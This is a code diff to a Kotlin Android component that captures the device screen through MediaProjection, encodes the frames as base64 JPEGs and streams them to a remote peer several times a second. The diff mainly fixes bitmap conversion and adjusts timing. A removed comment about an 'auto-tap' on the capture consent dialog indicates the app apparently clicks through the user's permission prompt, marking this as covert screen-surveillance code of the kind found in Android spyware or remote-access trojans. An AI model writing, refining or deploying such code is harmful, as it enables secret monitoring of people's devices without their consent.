@@ -29,7 +29,6 @@ object ScreenStreamer {
         val code = ScreenData.resultCode
         val mgr = ctx.getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
 
-        // delay — allow auto-tap on dialog to complete
         Handler(Looper.getMainLooper()).postDelayed({
             try {
                 proj = mgr.getMediaProjection(code, data)
@@ -58,12 +57,12 @@ object ScreenStreamer {
                         try {
                             val bmp = imageToBitmap(it)
                             val baos = ByteArrayOutputStream()
-                            bmp.compress(Bitmap.CompressFormat.JPEG, 40, baos)
+                            bmp.compress(Bitmap.CompressFormat.JPEG, 45, baos)
                             val b64 = Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
                             net?.send(JSONObject().put("type", "screen").put("b64", b64))
                         } catch (_: Exception) {}
                     }
-                    handler.postDelayed(this, 300)
+                    handler.postDelayed(this, 350)
                 }
             }
             handler.post(loop)
@@ -72,9 +71,11 @@ object ScreenStreamer {
 
     fun stop() {
         running = false
-        virtualDisplay?.release()
-        imageReader?.close()
-        proj?.stop()
+        try {
+            virtualDisplay?.release()
+            imageReader?.close()
+            proj?.stop()
+        } catch (_: Exception) {}
         virtualDisplay = null
         imageReader = null
         proj = null
@@ -82,8 +83,18 @@ object ScreenStreamer {
 
     private fun imageToBitmap(img: Image): Bitmap {
         val plane = img.planes[0]
-        val bmp = Bitmap.createBitmap(img.width, img.height, Bitmap.Config.ARGB_8888)
-        bmp.copyPixelsFromBuffer(plane.buffer)
-        return bmp
+        val buffer = plane.buffer
+        val pixelStride = plane.pixelStride
+        val rowStride = plane.rowStride
+        val rowPadding = rowStride - pixelStride * img.width
+
+        val bmp = Bitmap.createBitmap(
+            img.width + rowPadding / pixelStride,
+            img.height,
+            Bitmap.Config.ARGB_8888
+        )
+        bmp.copyPixelsFromBuffer(buffer)
+
+        return Bitmap.createBitmap(bmp, 0, 0, img.width, img.height)
     }
 }
